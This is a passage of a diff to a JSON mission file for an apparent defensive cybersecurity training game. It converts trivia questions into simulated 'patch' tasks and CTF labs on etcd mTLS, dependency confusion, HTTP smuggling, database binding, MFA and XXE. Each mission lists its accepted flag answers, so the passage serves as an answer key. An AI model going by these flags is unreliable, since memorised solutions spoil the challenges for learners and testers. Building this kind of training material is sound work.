+      "lesson": "RPKI Route Origin Authorizations (ROAs) drop unauthorized BGP prefix announcements automatically."
     },
     {
       "num": 92,
@@ -1810,16 +3598,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AppSec & Containers",
-      "title": "Software Bill of Materials Standard",
-      "prompt": "After Log4Shell and XZ Utils supply-chain attacks, governments require a machine-readable inventory of every nested library inside a build. Name this 4-letter acronym.",
+      "category": "Misc",
+      "domain": "Supply Chain Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live CycloneDX SBOM Generation",
+      "prompt": "[⚡ LIVE ACTION] Generate a verifiable Software Bill of Materials across all build dependencies LIVE via \"patch sbom generate\"!",
       "answers": [
-        "sbom",
-        "software bill of materials"
+        "fs{patch_sbom_gen}"
       ],
-      "hint": "Short for Software Bill of Materials.",
-      "toolHint": "status",
-      "lesson": "Generating CycloneDX or SPDX SBOMs in CI lets security teams locate vulnerable transitive dependencies in seconds."
+      "actionPatterns": [
+        "^patch\\s+sbom\\s+generate$"
+      ],
+      "actionExample": "patch sbom generate",
+      "hint": "Execute live command: patch sbom generate",
+      "toolHint": "patch",
+      "lesson": "Machine-readable CycloneDX/SPDX SBOMs locate vulnerable transitive libraries in seconds."
     },
     {
       "num": 93,
@@ -1828,15 +3622,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AppSec & Containers",
-      "title": "Kubernetes Cluster Secret Store",
-      "prompt": "Cloud Audit -> Misconfigured firewall exposed TCP/2379 on a Kubernetes control plane without mTLS, allowing unauthenticated reads of all cluster Secrets. Name this 4-letter datastore.",
+      "category": "Misc",
+      "domain": "Cloud & K8s Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live Kubernetes etcd Mutual-TLS Lock",
+      "prompt": "[⚡ LIVE ACTION] Seal exposed Kubernetes cluster secret store TCP/2379 with mutual TLS + encryption at rest LIVE via \"patch etcd mtls\"!",
       "answers": [
-        "etcd"
+        "fs{patch_etcd_mtls}"
       ],
-      "hint": "Distributed key-value store backing Kubernetes (4 letters).",
-      "toolHint": "status",
-      "lesson": "Always bind etcd to private interfaces, require mutual TLS client certificates, and enable encryption at rest."
+      "actionPatterns": [
+        "^patch\\s+etcd\\s+mtls$"
+      ],
+      "actionExample": "patch etcd mtls",
+      "hint": "Execute live command: patch etcd mtls",
+      "toolHint": "patch",
+      "lesson": "Always bind etcd to private interfaces, require mTLS client certs, and encrypt Secrets at rest."
     },
     {
       "num": 94,
@@ -1845,17 +3646,23 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "AppSec & Containers",
-      "title": "Supply Chain Dependency Confusion",
-      "prompt": "An attacker registers a public npm/PyPI package with the exact same name as a company's internal private package at version 99.0.0 so CI installs it. Name this 2-word attack: Dependency _____.",
+      "category": "Misc",
+      "domain": "Supply Chain Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live Dependency Confusion Lockfile Pinning",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/opt/app/package.json\" (\"cat /opt/app/package.json\") — \"internal-auth-helper\": \"^99.0.0\" was hijacked from public npm! Fix it LIVE via \"patch supply-chain pin-lockfile\"!",
       "answers": [
-        "dependency confusion",
-        "confusion",
-        "namespace confusion"
+        "fs{dep_confusion_99}",
+        "fs{patch_lockfile_pin}"
       ],
-      "hint": "Dependency C________.",
-      "toolHint": "status",
-      "lesson": "Use scoped registries (@org/pkg), lockfiles with SHA-512 integrity hashes, and private registry pinning."
+      "actionPatterns": [
+        "^patch\\s+supply-chain\\s+pin-lockfile$"
+      ],
+      "actionExample": "patch supply-chain pin-lockfile",
+      "hint": "Step 1: cat /opt/app/package.json  |  Step 2: patch supply-chain pin-lockfile",
+      "toolHint": "patch",
+      "lesson": "Use scoped registries (@org/pkg), private registry pinning, and SHA-512 lockfile integrity hashes."
     },
     {
       "num": 95,
@@ -1864,15 +3671,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Malware & MITRE",
-      "title": "Malware Pattern Matching Language",
-      "prompt": "Threat researchers write portable binary and string signature rules (\"rule Suspicious_ELF { strings: ... condition: ... }\") using what 4-letter open-source engine?",
+      "category": "Forensics",
+      "domain": "Malware Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "YARA Binary Signature Rule Verification",
+      "prompt": "[FORENSICS LAB] Inspect \"/lab/evidence/yara_sigma_soc.txt\" via \"grep YARA yara_sigma_soc.txt\" and submit the exact FS{...} flag embedded in Rule #1!",
       "answers": [
-        "yara"
+        "fs{yara_elf_rule}"
       ],
-      "hint": "Created by VirusTotal — 4 letters starting with Y.",
-      "toolHint": "status",
-      "lesson": "YARA lets blue teams scan disks, RAM dumps, and uploads deterministically for specific malware family artifacts."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep YARA yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "YARA enables deterministic binary and memory pattern hunting across endpoints and upload gateways."
     },
     {
       "num": 96,
@@ -1881,15 +3693,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Malware & MITRE",
-      "title": "Generic SIEM Detection Format",
-      "prompt": "While YARA matches files and Snort/Suricata match packets, what 5-letter YAML open standard writes vendor-neutral SIEM log detection rules?",
+      "category": "Forensics",
+      "domain": "Malware Forensics",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Sigma SIEM YAML Detection Verification",
+      "prompt": "[FORENSICS LAB] Inspect \"/lab/evidence/yara_sigma_soc.txt\" via \"grep SIGMA yara_sigma_soc.txt\" and submit the exact FS{...} flag embedded in Rule #2!",
       "answers": [
-        "sigma"
+        "fs{sigma_siem_yaml}"
       ],
-      "hint": "Greek letter (5 letters) — compiles to Splunk, Elastic, Sentinel, QRadar.",
-      "toolHint": "status",
-      "lesson": "Sigma rules allow SOC analysts to share threat-hunting detections across completely different SIEM platforms."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: grep SIGMA yara_sigma_soc.txt",
+      "toolHint": "grep",
+      "lesson": "Sigma writes portable vendor-neutral SIEM detection rules compiling to Splunk, Elastic, and Wazuh."
     },
     {
       "num": 97,
@@ -1898,16 +3715,23 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Linux & Kernel",
-      "title": "In-Kernel Runtime Security Engine",
-      "prompt": "Modern Linux EDR and cloud-native firewalls (Falco, Cilium, Tetragon) trace syscalls and drop malicious packets inside the kernel safely using what 4-letter technology?",
+      "category": "Web",
+      "domain": "Network Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live HTTP/2 CL.TE Request Smuggling Fix",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"pcap http_smuggle.pcap\" — catch the CL.TE desync smuggling GET /admin-flag! Eliminate HTTP/1.1 desync LIVE via \"patch smuggle http2\"!",
       "answers": [
-        "ebpf",
-        "bpf"
+        "fs{clte_http2_fix}",
+        "fs{patch_smuggle_h2}"
       ],
-      "hint": "Extended Berkeley Packet Filter (4 letters).",
-      "toolHint": "status",
-      "lesson": "eBPF provides near-zero-overhead syscall observability and runtime enforcement without risky kernel modules."
+      "actionPatterns": [
+        "^patch\\s+smuggle\\s+http2$"
+      ],
+      "actionExample": "patch smuggle http2",
+      "hint": "Step 1: pcap http_smuggle.pcap  |  Step 2: patch smuggle http2",
+      "toolHint": "patch",
+      "lesson": "Running binary-framed HTTP/2 end-to-end and rejecting ambiguous CL+TE headers eliminates smuggling."
     },
     {
       "num": 98,
@@ -1916,16 +3740,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Network Forensics",
-      "title": "Mutual Certificate Authentication",
-      "prompt": "Zero-Trust service meshes require BOTH the server AND the client to present signed X.509 certificates during the TLS handshake. Name this 4-letter protocol shorthand.",
+      "category": "Web",
+      "domain": "Cloud Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live Cloudflare Authenticated Origin Pulls (mTLS)",
+      "prompt": "[⚡ LIVE ACTION] Stop origin-IP WAF bypass attacks by enforcing Cloudflare mTLS client certificates on origin TCP/443 LIVE via \"patch cloudflare aop\"!",
       "answers": [
-        "mtls",
-        "mutual tls"
+        "fs{patch_cf_aop}"
       ],
-      "hint": "m + TLS.",
-      "toolHint": "status",
-      "lesson": "mTLS prevents rogue machines on an internal network from even establishing a TCP application session with APIs."
+      "actionPatterns": [
+        "^patch\\s+cloudflare\\s+aop$"
+      ],
+      "actionExample": "patch cloudflare aop",
+      "hint": "Execute live command: patch cloudflare aop",
+      "toolHint": "patch",
+      "lesson": "Authenticated Origin Pulls + firewalling TCP/443 strictly to proxy IP ranges defeat origin bypass."
     },
     {
       "num": 99,
@@ -1934,15 +3764,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Misc",
       "domain": "Network Forensics",
-      "title": "CIDR /27 Incident Containment",
-      "prompt": "Critical Containment -> Ransomware beacon originated at 10.99.240.142/27. Use \"cidr 10.99.240.142/27\" and submit the exact LAST usable host IP in that subnet.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "CIDR /27 Last Usable Host Containment",
+      "prompt": "[NETWORK LAB] Ransomware beacon originated at 10.99.240.142/27. Run \"cidr 10.99.240.142/27\" and submit the exact LAST usable host IP (broadcast - 1)!",
       "answers": [
         "10.99.240.158"
       ],
-      "hint": "Run: cidr 10.99.240.142/27 — read \"Usable Range\" end IP!",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cidr 10.99.240.142/27 — subtract 1 from the Broadcast IP (10.99.240.159 -> 10.99.240.158)!",
       "toolHint": "cidr",
-      "lesson": "Fast, exact subnet isolation stops lateral spread during live ransomware response without taking down adjacent systems."
+      "lesson": "Exact subnet containment halts lateral ransomware spread without knocking adjacent segments offline."
     },
     {
       "num": 100,
@@ -1951,13 +3786,17 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Crypto",
       "domain": "SOC & Crypto",
-      "title": "Grandmaster Final — Multi-Stage Boss",
-      "prompt": "FINAL BOSS (CTF-100) -> Combine 4 tools on this live artifact! JWT: \"eyJhbGciOiJFZERTQSIsInRpZXIiOiJFTElURSJ9.eyJvcCI6IkNURi0xMDAiLCJwYXlsb2FkIjoiMTIgN2UgNzkgN2UgNjYgNzkgNmEgNzkgNjUgNDcgMWYgNzkgNDkgNjUgNzkgN2QgN2EgNjEgNzkgN2UgNjEgN2QgNDQgN2IgNmQgNjUgMWUgN2QifQ.verified\". Decode JWT -> xor 0x2F <payload> -> rev -> b64dec!",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Quad-Stage Elite Boss (JWT -> XOR -> Rev -> B64)",
+      "prompt": "[CRYPTO BOSS] Combine 4 offline tools on this live artifact! JWT: \"eyJhbGciOiJFZERTQSIsInRpZXIiOiJFTElURSJ9.eyJvcCI6IkNURi0xMDAiLCJwYXlsb2FkIjoiMTYgNjEgMWUgN2EgN2YgNjUgMWYgNzcgNTggNmUgN2IgNjIgNDkgNjUgNzkgN2QgN2EgNjEgNzkgN2UgNjEgN2QgNDQgN2IgNmQgNjUgMWUgN2QgMTggNjEgNDMgN2QifQ.verified\". Chain: jwtdec -> xor 0x2F <payload> -> rev -> b64dec!",
       "answers": [
-        "grandmaster_whitehat",
-        "fs{grandmaster_whitehat}"
+        "fs{grandmaster_100_boss}"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Chain: jwtdec <tok> -> xor 0x2F <payload> -> rev <out> -> b64dec <out>",
       "toolHint": "jwtdec",
       "lesson": "Multi-stage cryptographic recovery proves disciplined end-to-end blue-team analytical skill!"
@@ -1969,18 +3808,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "Account Defense",
-      "title": "Phishing-Resistant Hardware MFA",
-      "prompt": "Scammers use AiTM phishing proxies to steal 6-digit SMS and app OTP codes. Which 5-character open authentication standard (used by YubiKey & Passkeys) binds login cryptographically to the real domain?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Live Phishing-Resistant FIDO2 MFA Upgrade",
+      "prompt": "[⚡ LIVE ACTION] AiTM phishing proxies intercept SMS & TOTP codes. Upgrade operator authentication to hardware-bound FIDO2/WebAuthn passkeys LIVE via \"patch mfa fido2\"!",
       "answers": [
-        "fido2",
-        "webauthn",
-        "passkey",
-        "u2f"
+        "fs{patch_mfa_fido2}"
       ],
-      "hint": "Starts with FIDO... (or WebAuthn).",
-      "toolHint": "status",
-      "lesson": "FIDO2 / WebAuthn passkeys verify the exact TLS origin domain in hardware, neutralizing phishing proxies completely."
+      "actionPatterns": [
+        "^patch\\s+mfa\\s+fido2$"
+      ],
+      "actionExample": "patch mfa fido2",
+      "hint": "Execute live command: patch mfa fido2",
+      "toolHint": "patch",
+      "lesson": "FIDO2/WebAuthn cryptographically binds login to the real TLS domain, defeating phishing proxies completely."
     },
     {
       "num": 102,
@@ -1989,15 +3832,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "Database Defense",
-      "title": "Loopback-Only Database Binding",
-      "prompt": "You deploy PostgreSQL or Redis for a local web server and must prevent external internet scanners from reaching the DB port. Which exact IPv4 loopback address should you bind it to?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Live PostgreSQL Loopback Binding Hardening",
+      "prompt": "[⚡ LIVE ACTION] Run \"ss -tulnp\" — PostgreSQL is exposed publicly on 0.0.0.0:5432! Bind it strictly to 127.0.0.1 LIVE via \"patch postgres bind=127.0.0.1\"!",
       "answers": [
-        "127.0.0.1",
-        "localhost"
+        "fs{patch_pg_bind}"
       ],
-      "hint": "Standard IPv4 loopback address starting with 127.",
-      "toolHint": "status",
+      "actionPatterns": [
+        "^patch\\s+postgres\\s+bind=127\\.0\\.0\\.1$"
+      ],
+      "actionExample": "patch postgres bind=127.0.0.1",
+      "hint": "Step 1: ss -tulnp  |  Step 2: patch postgres bind=127.0.0.1",
+      "toolHint": "patch",
       "lesson": "Binding databases strictly to 127.0.0.1 or a private WireGuard interface eliminates direct internet DB attacks."
     },
     {
@@ -2007,16 +3856,23 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Webserver Defense",
-      "title": "Disable Nginx Directory Listing",
-      "prompt": "Misconfigured webservers expose raw directory listings of /backups/ or /uploads/. Which 9-letter Nginx directive must be set to \"off\" to stop directory browsing?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Live Exposed .git Directory Block",
+      "prompt": "[⚡ LIVE ACTION] Probe \"curl http://10.10.50.90/.git/HEAD\" — private repo metadata is publicly readable! Seal dot-directories LIVE via \"patch nginx deny-git\"!",
       "answers": [
-        "autoindex",
-        "autoindex off"
+        "fs{git_head_exposed_90}",
+        "fs{patch_nginx_denygit}"
       ],
-      "hint": "Single word combining auto + index.",
-      "toolHint": "status",
-      "lesson": "Setting \"autoindex off;\" and \"server_tokens off;\" hides file listings and exact version banners from scanners."
+      "actionPatterns": [
+        "^patch\\s+nginx\\s+deny-git$"
+      ],
+      "actionExample": "patch nginx deny-git",
+      "hint": "Step 1: curl http://10.10.50.90/.git/HEAD  |  Step 2: patch nginx deny-git",
+      "toolHint": "patch",
+      "lesson": "Always deny public HTTP access to hidden dotfiles (/.git) and never deploy .git folders to webroot."
     },
     {
       "num": 104,
@@ -2025,18 +3881,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "Account Defense",
-      "title": "SIM-Swap Account Hijack Defense",
-      "prompt": "Fraudsters bribe or trick mobile carriers into transferring a victim's phone number to a rogue SIM card to intercept text-message login codes. Name this 2-word attack (___ Swap).",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Live SIM-Swap SMS 2FA Elimination",
+      "prompt": "[⚡ LIVE ACTION] Eliminate carrier SIM-swap account hijacking by replacing SMS 2FA with TOTP/FIDO2 LIVE via \"patch sim-swap totp-fido2\"!",
       "answers": [
-        "sim swap",
-        "sim-swap",
-        "sim swapping",
-        "sim jacking"
+        "fs{patch_simswap}"
       ],
-      "hint": "Two words: SIM ____.",
-      "toolHint": "status",
-      "lesson": "Never use SMS as your primary 2FA on email, banking, or social media — switch to TOTP authenticator apps or FIDO2 hardware keys."
+      "actionPatterns": [
+        "^patch\\s+sim-swap\\s+totp-fido2$"
+      ],
+      "actionExample": "patch sim-swap totp-fido2",
+      "hint": "Execute live command: patch sim-swap totp-fido2",
+      "toolHint": "patch",
+      "lesson": "Never rely on SMS as primary 2FA for banking, email, or developer accounts — use hardware FIDO2 or TOTP."
     },
     {
       "num": 105,
@@ -2045,19 +3905,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "Backup Defense",
-      "title": "Ransomware-Proof 3-2-1 Backup Rule",
-      "prompt": "In the classic 3-2-1 backup strategy (3 copies, 2 media types, 1 offsite), what crucial 4th property ensures even a compromised admin account cannot delete or encrypt your offsite backup?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Live Ransomware-Proof Immutable 3-2-1 Lock",
+      "prompt": "[⚡ LIVE ACTION] Lock offsite 3-2-1 backups into append-only WORM immutable storage so ransomware cannot wipe snapshots LIVE via \"patch backup immutable\"!",
       "answers": [
-        "immutable",
-        "air-gapped",
-        "offline",
-        "immutability",
-        "worm"
+        "fs{patch_backup_worm}"
       ],
-      "hint": "Read-only / unchangeable backups (starts with immut... or offline).",
-      "toolHint": "status",
-      "lesson": "Immutable object-lock or offline air-gapped backups guarantee clean recovery from ransomware without ever paying extortion."
+      "actionPatterns": [
+        "^patch\\s+backup\\s+immutable$"
+      ],
+      "actionExample": "patch backup immutable",
+      "hint": "Execute live command: patch backup immutable",
+      "toolHint": "patch",
+      "lesson": "Immutable/air-gapped 3-2-1 backups guarantee clean recovery from ransomware without ever paying extortion."
     },
     {
       "num": 106,
@@ -2066,17 +3929,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "Database Defense",
-      "title": "PostgreSQL Modern Password Hash",
-      "prompt": "In PostgreSQL pg_hba.conf, legacy \"md5\" password auth is deprecated. Which modern salted challenge-response method (scram-___-___) should defenders enforce?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live PostgreSQL SCRAM-SHA-256 Upgrade",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/postgresql/pg_hba.conf\" (\"cat /etc/postgresql/pg_hba.conf\") — legacy md5 auth is active! Upgrade LIVE via \"patch postgres scram-sha-256\"!",
       "answers": [
-        "scram-sha-256",
-        "scram-sha256",
-        "scram"
+        "fs{pg_scram_256}",
+        "fs{patch_pg_scram}"
       ],
-      "hint": "SCRAM paired with SHA-256 (hyphenated).",
-      "toolHint": "status",
-      "lesson": "Enforcing scram-sha-256 plus hostssl in pg_hba.conf protects database credentials in transit and at rest."
+      "actionPatterns": [
+        "^patch\\s+postgres\\s+scram-sha-256$"
+      ],
+      "actionExample": "patch postgres scram-sha-256",
+      "hint": "Step 1: cat /etc/postgresql/pg_hba.conf  |  Step 2: patch postgres scram-sha-256",
+      "toolHint": "patch",
+      "lesson": "Enforcing scram-sha-256 plus hostssl in pg_hba.conf protects database credentials cleanly."
     },
     {
       "num": 107,
@@ -2085,16 +3954,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Web",
       "domain": "Webserver Defense",
-      "title": "Nginx Request Rate-Limiting Directive",
-      "prompt": "To stop brute-force login floods and Layer-7 scraper abuse at the webserver edge, which Nginx http-block directive defines a shared per-IP rate zone (limit_req_____)?",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live Nginx Edge Rate-Limiting Deployment",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/nginx/nginx.conf\" — limit_req_zone is missing! Deploy per-IP edge rate limiting LIVE via \"patch nginx rate-limit\"!",
       "answers": [
-        "limit_req_zone",
-        "limit_req"
+        "fs{patch_nginx_ratelimit}"
       ],
-      "hint": "limit_req_ + 4-letter word for area.",
-      "toolHint": "status",
-      "lesson": "Pairing limit_req_zone with burst/nodelay stops automated credential stuffing before requests ever hit your app or database."
+      "actionPatterns": [
+        "^patch\\s+nginx\\s+rate-limit$"
+      ],
+      "actionExample": "patch nginx rate-limit",
+      "hint": "Execute live command: patch nginx rate-limit",
+      "toolHint": "patch",
+      "lesson": "Pairing limit_req_zone with burst/nodelay stops brute-force floods before requests ever reach your database."
     },
     {
       "num": 108,
@@ -2103,17 +3978,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "Account Defense",
-      "title": "Rogue Third-Party Social App Cleanup",
-      "prompt": "Attackers trick creators into approving malicious \"Analytics Booster\" social media integrations that keep access even after a password change. Which 5-letter authorization protocol tokens must you revoke in Connected Apps?",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live Rogue OAuth Connected Apps Revocation",
+      "prompt": "[⚡ LIVE ACTION] A trojanized third-party analytics app retained OAuth refresh tokens after a password reset! Revoke rogue OAuth tokens LIVE via \"patch oauth revoke-apps\"!",
       "answers": [
-        "oauth",
-        "oauth2",
-        "oauth 2.0"
+        "fs{patch_oauth_revoke}"
       ],
-      "hint": "Open Authorization standard (5 letters).",
-      "toolHint": "status",
-      "lesson": "After any suspected account compromise, change passwords, log out all sessions, AND revoke every suspicious OAuth connected app!"
+      "actionPatterns": [
+        "^patch\\s+oauth\\s+revoke-apps$"
+      ],
+      "actionExample": "patch oauth revoke-apps",
+      "hint": "Execute live command: patch oauth revoke-apps",
+      "toolHint": "patch",
+      "lesson": "After any account compromise, rotate passwords, log out all sessions, AND revoke every untrusted OAuth app!"
     },
     {
       "num": 109,
@@ -2122,16 +4002,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
+      "category": "Misc",
       "domain": "Anti-Scam Defense",
-      "title": "Business Email Compromise Acronym",
-      "prompt": "Scammers spoof a CEO or vendor email requesting an urgent bank wire change. Name this 3-letter financial cybercrime category (mitigated via out-of-band phone callback verification).",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Live DMARC Reject Email Spoofing Lock",
+      "prompt": "[⚡ LIVE ACTION] Enforce strict DMARC p=reject + SPF/DKIM alignment to block CEO/vendor BEC spoofing LIVE via \"patch email dmarc=reject\"!",
       "answers": [
-        "bec",
-        "business email compromise"
+        "fs{patch_email_dmarc}"
       ],
-      "hint": "3-letter acronym: Business Email Compromise.",
-      "toolHint": "status",
-      "lesson": "Never authorize wire transfers or gift-card purchases from email alone — always verify on a previously known phone number."
+      "actionPatterns": [
+        "^patch\\s+email\\s+dmarc=reject$"
+      ],
+      "actionExample": "patch email dmarc=reject",
+      "hint": "Execute live command: patch email dmarc=reject",
+      "toolHint": "patch",
+      "lesson": "Always verify urgent payment changes via out-of-band phone callback AND enforce DMARC p=reject."
     },
     {
       "num": 110,
@@ -2140,15 +4026,23 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Blue Team Tools",
-      "title": "Open-Source Linux Security Auditor",
-      "prompt": "Which popular 5-letter open-source Linux auditing CLI tool (\"sudo <tool> audit system\") scans Debian/Ubuntu servers for weak SSH configs, missing firewalls, kernel settings, and gives a hardening score?",
+      "category": "Misc",
+      "domain": "Database Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Live Redis Loopback Bind Lock",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/redis/redis.conf\" (\"cat /etc/redis/redis.conf\") — Redis is bound to 0.0.0.0:6379! Bind it strictly to loopback LIVE via \"patch redis bind=127.0.0.1\"!",
       "answers": [
-        "lynis"
+        "fs{redis_bind_loopback}",
+        "fs{patch_redis_bind}"
       ],
-      "hint": "5-letter security auditing tool by CISOfy starting with Ly...",
-      "toolHint": "status",
-      "lesson": "Running \"sudo lynis audit system\" quarterly gives solo defenders and blue teams an instant prioritized hardening checklist."
+      "actionPatterns": [
+        "^patch\\s+redis\\s+bind=127\\.0\\.0\\.1$"
+      ],
+      "actionExample": "patch redis bind=127.0.0.1",
+      "hint": "Step 1: cat /etc/redis/redis.conf  |  Step 2: patch redis bind=127.0.0.1",
+      "toolHint": "patch",
+      "lesson": "Unauthenticated Redis on 0.0.0.0:6379 is hijacked within minutes — always bind to 127.0.0.1."
     },
     {
       "num": 111,
@@ -2157,18 +4051,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Web",
       "domain": "Webserver Defense",
-      "title": "Stop Webshell Execution in Uploads",
-      "prompt": "A classic website compromise lets an attacker upload evil.php into /var/www/uploads/ and visit it to gain RCE. Besides validating magic bytes, what must your webserver block inside /uploads/? (Two words: script _____ or PHP execution).",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Uploads PHP Execution Block",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/nginx/nginx.conf\" — /uploads/ forwards files to PHP FastCGI (webshell RCE risk!). Disable script execution in /uploads/ LIVE via \"patch nginx no-exec-uploads\"!",
       "answers": [
-        "script execution",
-        "php execution",
-        "code execution",
-        "execution"
+        "fs{patch_nginx_noexec}"
       ],
-      "hint": "Never allow the webserver to execute uploaded files (______ execution).",
-      "toolHint": "status",
-      "lesson": "Store user uploads outside webroot or serve /uploads/ strictly as static downloads with execution disabled and random filenames."
+      "actionPatterns": [
+        "^patch\\s+nginx\\s+no-exec-uploads$"
+      ],
+      "actionExample": "patch nginx no-exec-uploads",
+      "hint": "Step 1: cat /etc/nginx/nginx.conf  |  Step 2: patch nginx no-exec-uploads",
+      "toolHint": "patch",
+      "lesson": "Serve user uploads strictly as static files outside webroot with script execution completely disabled."
     },
     {
       "num": 112,
@@ -2177,16 +4075,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Misc",
       "domain": "Database Defense",
-      "title": "Redis Authentication Directive",
-      "prompt": "Unauthenticated Redis instances exposed on TCP/6379 are hijacked within minutes by cryptominers and SSH-key writers. Which 11-letter redis.conf directive enforces password authentication (and pairs with ACLs)?",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live Redis ACL & requirepass Lock",
+      "prompt": "[⚡ LIVE ACTION] In \"/etc/redis/redis.conf\", requirepass is commented out! Enforce strong Redis ACL authentication LIVE via \"patch redis requirepass=on\"!",
       "answers": [
-        "requirepass",
-        "acl"
+        "fs{patch_redis_pass}"
       ],
-      "hint": "Combines require + pass.",
-      "toolHint": "status",
-      "lesson": "Always bind Redis to 127.0.0.1, enable ACL/requirepass, and rename or disable dangerous commands like FLUSHALL and CONFIG."
+      "actionPatterns": [
+        "^patch\\s+redis\\s+requirepass(=on)?$"
+      ],
+      "actionExample": "patch redis requirepass=on",
+      "hint": "Execute live command: patch redis requirepass=on",
+      "toolHint": "patch",
+      "lesson": "Enable Redis requirepass/ACLs and disable dangerous commands like FLUSHALL and CONFIG."
     },
     {
       "num": 113,
@@ -2195,19 +4099,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
+      "category": "Misc",
       "domain": "Account Defense",
-      "title": "Infostealer Session Hijack Response",
-      "prompt": "A creator ran a trojanized \"sponsor PDF/EXE\" that stole browser cookies, bypassing 2FA on YouTube/X/Facebook. Changing the password alone sometimes fails — what active browser artifacts must be revoked immediately?",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Infostealer Session Cookie Revocation",
+      "prompt": "[⚡ LIVE ACTION] An infostealer hijacked active browser session cookies! Invalidate all active session tokens globally LIVE via \"patch session revoke-all\"!",
       "answers": [
-        "sessions",
-        "session cookies",
-        "cookies",
-        "tokens",
-        "active sessions"
+        "fs{patch_session_revoke}"
       ],
-      "hint": "Sign out all active ________ / revoke stolen ________.",
-      "toolHint": "status",
-      "lesson": "Infostealers hijack live session cookies; immediately clean/reinstall the infected OS, then use \"Sign out of all devices\" + rotate passwords from a clean device!"
+      "actionPatterns": [
+        "^patch\\s+session\\s+revoke-all$"
+      ],
+      "actionExample": "patch session revoke-all",
+      "hint": "Execute live command: patch session revoke-all",
+      "toolHint": "patch",
+      "lesson": "Reinstalling clean OS + signing out ALL active sessions + rotating credentials defeats cookie infostealers."
     },
     {
       "num": 114,
@@ -2216,15 +4123,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Blue Team Tools",
-      "title": "Open-Source SIEM & Host EDR Platform",
-      "prompt": "Which 5-letter open-source XDR/SIEM platform (agent + manager + dashboard) provides free real-time File Integrity Monitoring (FIM), vulnerability detection, and log alerting for blue teams?",
+      "category": "Web",
+      "domain": "Web Hardening",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Live XML Parser DTD Disabling",
+      "prompt": "[⚡ LIVE ACTION] Earlier \"grep ENTITY /var/log/waf.log\" caught an XXE attack! Disable external DTD resolution in the XML parser LIVE via \"patch xml disable-dtd\"!",
       "answers": [
-        "wazuh"
+        "fs{patch_xml_nodtd}"
       ],
